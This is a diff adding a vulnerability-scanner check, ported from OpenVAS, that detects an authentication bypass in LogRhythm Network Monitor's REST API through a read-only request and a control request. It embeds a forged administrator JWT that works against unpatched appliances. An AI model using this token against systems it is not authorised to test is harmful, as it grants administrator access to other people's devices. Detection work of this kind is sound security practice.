@@ -1,0 +1,95 @@
+# LogRhythm Network Monitor REST API accepts a forged admin token (hardcoded JWT signing secret, no CVE)
+#
+# The Network Monitor web service signs its session tokens with a secret that is the same on every
+# appliance, so an admin token forged with it is accepted by the API.
+#
+# Detection (QoD 75):
+#   1. GET /api/systemInfo with the forged admin token in the `token` header answers 200 and the
+#      JSON holds "licensedName" and "versions".
+#   2. Control: the same request with a made-up token must not return that data (a service that
+#      answers the system information to everybody has no authentication to bypass).
+# Only a read-only status call is made.
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_logrhythm_netmon_auth_bypass_vuln.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.106798, GPL-2.0-only). Improvement over the NASL: the control request
+# with an invalid token, and a 200 status requirement.
+uid: 6cc8421d-1229-497c-9c96-048e304c396c
+name: "LogRhythm Network Monitor API authentication bypass with a forged token"
+description: |
+  The REST API of LogRhythm Network Monitor accepts session tokens signed with a secret shared by
+  all installations, so anyone can forge an administrator token and call the API without a
+  password.
+
+  This check calls GET /api/systemInfo with a pre-built admin token and reports the vulnerability
+  when the reply is HTTP 200 with the system information (licensedName and versions) while the
+  same request with an invalid token is refused. The call only reads status information.
+cves: []
+severity: critical
+category: auth-bypass
+confidence_base: 0.30
+tags: [logrhythm, netmon, jwt, auth-bypass, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2017/gb_logrhythm_netmon_auth_bypass_vuln.nasl (GPL-2.0-only)
+  - "https://www.logrhythm.com/"
+
+steps:
+  - id: init-forged
+    action: set_var
+    var_name: forged
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: forged
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/api/systemInfo"
+    headers:
+      token: "eyJhbGciOiJIUzUxMiIsInR5cCI6IkpXVCJ9.eyJpYXQiOjE0OTMzODU0MjAsImRhdGEiOnsidXNlcm5hbWUiOiJhZG1pbiIsInRpbWVUb1Jlc2V0UGFzcyI6ZmFsc2UsInJvbGUiOiJhZG1pbiIsImxpY2Vuc2VkIjp0cnVlfSwiZXhwIjoxNjUxMDY1NDIwfQ.oynktDKyLAE-NVy8nd9coUEF_E7XFCTXcukhZ1Rdo3bcSPnVCwvFQ-7UPFvjFGm5x8szX6A1hwJ-3EtE12ekuw"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: forged
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/api/systemInfo"
+    condition: 'forged.status == 200 && type_of(forged.body) == "string" && stridx(forged.body, "licensedName") >= 0 && stridx(forged.body, "versions") >= 0'
+    headers:
+      token: "noctis.invalid.token"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let f = if type_of(forged.body) == "string" { forged.body } else { "" };
+      let c = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      let leaked = stridx(c, "licensedName") >= 0 || stridx(c, "versions") >= 0;
+      if forged.status == 200 && stridx(f, "licensedName") >= 0 && stridx(f, "versions") >= 0 && ctl.status > 0 && !leaked { "NETMONBYPASS" } else { "none" }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v
+    pattern: "^NETMONBYPASS$"
+    on_match:
+      finding:
+        title: "LogRhythm Network Monitor API authentication bypass with a forged token"
+        description: "GET /api/systemInfo with a pre-built administrator token returned the system information (HTTP 200 with licensedName and versions), while the same request with an invalid token was refused. The token signing secret is shared by all installations, so anyone can call the API as administrator."
+        remediation: "Install the LogRhythm Network Monitor update that uses a per-installation signing secret, and restrict the web interface to trusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /api/systemInfo with a forged admin token: HTTP {{forged.status}} with licensedName/versions; control with an invalid token: HTTP {{ctl.status}}"
+      stop: true
